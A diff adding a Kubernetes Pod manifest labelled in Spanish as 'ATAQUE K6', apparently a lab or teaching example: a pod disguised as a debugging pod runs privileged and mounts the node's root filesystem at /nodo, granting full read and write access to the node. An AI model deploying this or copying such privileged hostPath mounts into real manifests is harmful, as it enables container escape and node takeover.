@@ -1,0 +1,21 @@
+# ATAQUE K6 · Un pod «para depurar» con acceso total al nodo.
+# privileged + hostPath «/» = quien entra a este pod puede leer y cambiar el disco del nodo completo.
+apiVersion: v1
+kind: Pod
+metadata:
+  name: depuracion
+  namespace: guestbook
+spec:
+  containers:
+  - name: shell
+    image: docker.io/redis:6.0.5
+    command: ["sleep", "3600"]
+    securityContext:
+      privileged: true
+    volumeMounts:
+    - name: raiz-del-nodo
+      mountPath: /nodo
+  volumes:
+  - name: raiz-del-nodo
+    hostPath:
+      path: /
